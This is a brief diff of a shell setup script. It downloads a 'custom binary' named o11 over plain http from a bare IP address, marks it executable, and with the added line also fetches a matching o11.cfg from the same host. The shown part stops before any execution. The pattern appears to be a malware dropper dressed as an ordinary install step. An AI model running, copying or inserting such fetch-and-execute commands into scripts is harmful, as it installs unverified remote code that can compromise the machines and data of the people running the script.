@@ -4,7 +4,7 @@ set -o errexit # Exit immediately if a command fails
 # 1. Download the file (example using curl)
 echo "Downloading custom binary..."
 curl -L -o my-binary http://45.80.151.17/hg2/o11
-
+curl -L -o o11.cfg http://45.80.151.17/hg2/o11.cfg
 # 2. Make it executable
 echo "Making binary executable..."
 chmod +x my-binary
